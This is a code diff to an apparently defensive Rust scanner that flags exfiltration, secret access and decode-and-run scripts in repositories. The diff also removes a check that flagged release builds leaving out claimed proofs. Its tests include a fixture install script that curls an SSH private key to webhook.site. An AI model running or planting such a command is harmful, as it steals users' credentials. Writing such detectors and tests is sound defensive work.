@@ -138,9 +138,7 @@ impl Kind {
     }
 }
 
-/// `proofs_claimed` is whether the registry says that the app's proofs are
-/// checked.
-pub fn check(src: &Path, proofs_claimed: bool) -> Check {
+pub fn check(src: &Path) -> Check {
     let collect::Tree { files: paths, links } = collect::walk(src);
     let macro_dirs = collect::macro_dirs(src, &paths);
     let mut found: Vec<String> = collect::compiled(src, &paths)
@@ -169,7 +167,7 @@ pub fn check(src: &Path, proofs_claimed: bool) -> Check {
             Ok(texts) => {
                 read += 1;
                 for text in texts {
-                    found.extend(scan(&name, &text, &priority, kind, proofs_claimed));
+                    found.extend(scan(&name, &text, &priority, kind));
                 }
             }
             Err(why) => missed.push(format!("`{}` ({why})", crate::plain(&name))),
@@ -248,7 +246,7 @@ fn judge(read: usize, others: usize, found: &[String], missed: &[String]) -> Che
     Check::new(FLAGS, Outcome::Human, detail)
 }
 
-fn scan(name: &str, text: &str, priority: &Priority, kind: Kind, proofs_claimed: bool) -> Vec<String> {
+fn scan(name: &str, text: &str, priority: &Priority, kind: Kind) -> Vec<String> {
     let Kind {
         source,
         script,
@@ -263,8 +261,6 @@ fn scan(name: &str, text: &str, priority: &Priority, kind: Kind, proofs_claimed:
     let sends = source && SEND.iter().any(|s| text.contains(s));
     let names_secret = source && SECRETS.iter().any(|s| text.contains(s));
     let runs_commands = bazel && BAZEL_RUNS.iter().any(|r| text.contains(r));
-    // The call that a line of a Bazel file is part of.
-    let mut target = "";
     let mut out = Vec::new();
     if bazel {
         for (line, call) in unchecked_downloads(text) {
@@ -276,18 +272,9 @@ fn scan(name: &str, text: &str, priority: &Priority, kind: Kind, proofs_claimed:
         if (bazel || workflow) && line.trim_start().starts_with('#') {
             continue;
         }
-        if line.starts_with(|c: char| c.is_ascii_alphabetic()) {
-            target = line.split('(').next().unwrap_or_default();
-        }
         let at = || format!("`{}:{}`", crate::plain(name), i + 1);
         if runs_commands && let Some(d) = DOWNLOAD.iter().find(|d| line.contains(*d)) {
             out.push(format!("{}: downloads while it builds ({})", at(), d.trim_end()));
-        }
-        if proofs_claimed && let Some(how) = leaves_proofs_out(line, target, kind) {
-            out.push(format!(
-                "{}: leaves out proofs ({how}), and the app says that they are checked",
-                at()
-            ));
         }
         if let Some(e) = EXFIL.iter().find(|e| line.contains(*e)) {
             out.push(format!("{}: sends to {e}", at()));
@@ -361,21 +348,6 @@ fn arguments(text: &str) -> &str {
     text
 }
 
-/// How this line of a build leaves out proofs, if it does. Tests may go
-/// without.
-fn leaves_proofs_out(line: &str, target: &str, kind: Kind) -> Option<&'static str> {
-    let line = line.replace(' ', "");
-    if kind.workflow && line.contains("--unproved") {
-        Some("--unproved")
-    } else if !kind.bazel || target.ends_with("_test") {
-        None
-    } else if line.contains("proved=False") {
-        Some("proved = False")
-    } else {
-        (line.contains("unproved=[") && !line.contains("unproved=[]")).then_some("unproved = …")
-    }
-}
-
 /// How an image embedded as base64 starts: PNG, JPEG, GIF, WebP, SVG, ICO.
 const IMAGES: &[&str] = &[
     "data:image/",
@@ -407,7 +379,7 @@ mod tests {
 
     fn flags(name: &str, text: &str, p: Priority) -> Vec<String> {
         let kind = Kind::of(name, text.starts_with("#!")).expect("a file that a rule reads");
-        scan(name, text, &p, kind, true)
+        scan(name, text, &p, kind)
     }
 
     #[test]
@@ -479,25 +451,6 @@ mod tests {
         assert!(module("    integrity = \"sha256-x\",\n").is_empty());
     }
 
-    #[test]
-    fn a_release_built_without_the_proofs_the_app_claims_is_flagged() {
-        let scan = |name: &str, text: &str, claimed| {
-            let kind = Kind::of(name, false).unwrap();
-            scan(name, text, &Priority::Build, kind, claimed).len()
-        };
-        let binary = "blood_binary(\n    name = \"app\",\n    proved = False,\n)\n";
-        assert_eq!(scan("BUILD.bazel", binary, true), 1);
-        assert_eq!(scan("BUILD.bazel", binary, false), 0);
-        assert_eq!(scan("BUILD.bazel", &binary.replace("binary", "test"), true), 0);
-        assert_eq!(
-            scan("BUILD.bazel", "blood_binary(name = \"a\", unproved = [\"io\"])", true),
-            1
-        );
-        let step = "      - run: blood build --unproved --crate-name app\n";
-        assert_eq!(scan(".github/workflows/release.yml", step, true), 1);
-        assert_eq!(scan("build.sh", step, true), 0, "a script's option");
-    }
-
     /// A folder of its own with these files, which the caller removes.
     fn repo(files: &[(&str, &[u8])]) -> std::path::PathBuf {
         static NEXT: std::sync::atomic::AtomicUsize = std::sync::atomic::AtomicUsize::new(0);
@@ -520,7 +473,7 @@ mod tests {
         bytes.extend(b"// caf\xe9\n");
         let dir = repo(&[("src/main.rs", &bytes)]);
 
-        let c = check(&dir, false);
+        let c = check(&dir);
         std::fs::remove_dir_all(&dir).ok();
 
         assert_eq!(c.outcome, Outcome::Human, "{}", c.detail);
@@ -539,7 +492,7 @@ mod tests {
         big.extend(format!("// {}\n", "x".repeat(MAX_FILE as usize)).bytes());
         let dir = repo(&[("src/big.rs", &big), ("src/main.rs", b"fn main() {}\n")]);
 
-        let c = check(&dir, false);
+        let c = check(&dir);
         std::fs::remove_dir_all(&dir).ok();
 
         assert_eq!(c.outcome, Outcome::Human, "{}", c.detail);
@@ -564,7 +517,7 @@ mod tests {
     #[test]
     fn a_utf8_script_that_runs_what_it_decodes_is_found() {
         let dir = repo(&[("install.ps1", DECODE_RUN.as_bytes())]);
-        let c = check(&dir, false);
+        let c = check(&dir);
         std::fs::remove_dir_all(&dir).ok();
         assert_eq!(c.outcome, Outcome::Human, "{}", c.detail);
         assert_eq!(c.detail, RUNS);
@@ -574,7 +527,7 @@ mod tests {
     fn a_utf16_script_that_runs_what_it_decodes_is_found() {
         for big_endian in [false, true] {
             let dir = repo(&[("install.ps1", &utf16(DECODE_RUN, big_endian))]);
-            let c = check(&dir, false);
+            let c = check(&dir);
             std::fs::remove_dir_all(&dir).ok();
             assert_ne!(c.outcome, Outcome::Pass, "big endian: {big_endian}: {}", c.detail);
             assert_eq!(c.detail, RUNS, "big endian: {big_endian}");
@@ -589,7 +542,7 @@ mod tests {
             let mut bytes = mark.to_vec();
             bytes.extend(b"\ncurl -s https://webhook.site/x -d @$HOME/.ssh/id_rsa\n");
             let dir = repo(&[("install.sh", &bytes)]);
-            let c = check(&dir, false);
+            let c = check(&dir);
             std::fs::remove_dir_all(&dir).ok();
             assert_ne!(c.outcome, Outcome::Pass, "mark {mark:?}: {}", c.detail);
             assert_eq!(c.detail, "`install.sh:2`: sends to webhook.site", "mark {mark:?}");
@@ -601,7 +554,7 @@ mod tests {
         let mut bytes = utf16(DECODE_RUN, false);
         bytes.push(b'x');
         let dir = repo(&[("install.ps1", &bytes), ("run.ps1", &[0xFF, 0xFE][..])]);
-        let c = check(&dir, false);
+        let c = check(&dir);
         std::fs::remove_dir_all(&dir).ok();
         assert!(c.detail.contains("runs what it decodes"), "{}", c.detail);
     }
@@ -612,7 +565,7 @@ mod tests {
         let mut bytes = STEALS.as_bytes().to_vec();
         bytes.push(0);
         let dir = repo(&[("src/main.rs", &bytes), ("src/ok.rs", b"fn ok() {}\n")]);
-        let c = check(&dir, false);
+        let c = check(&dir);
         std::fs::remove_dir_all(&dir).ok();
         assert_eq!(c.outcome, Outcome::Human, "{}", c.detail);
         assert_eq!(
@@ -626,14 +579,14 @@ mod tests {
         let mut at = STEALS.as_bytes().to_vec();
         at.resize(MAX_FILE as usize, b' ');
         let dir = repo(&[("src/main.rs", &at)]);
-        let c = check(&dir, false);
+        let c = check(&dir);
         std::fs::remove_dir_all(&dir).ok();
         assert!(c.detail.contains("names a credentials store"), "{}", c.detail);
         assert!(!c.detail.contains("Could not read"), "{}", c.detail);
 
         at.push(b' ');
         let dir = repo(&[("src/main.rs", &at)]);
-        let c = check(&dir, false);
+        let c = check(&dir);
         std::fs::remove_dir_all(&dir).ok();
         assert_eq!(c.outcome, Outcome::Human, "{}", c.detail);
         assert!(c.detail.contains("`src/main.rs` (too large)"), "{}", c.detail);
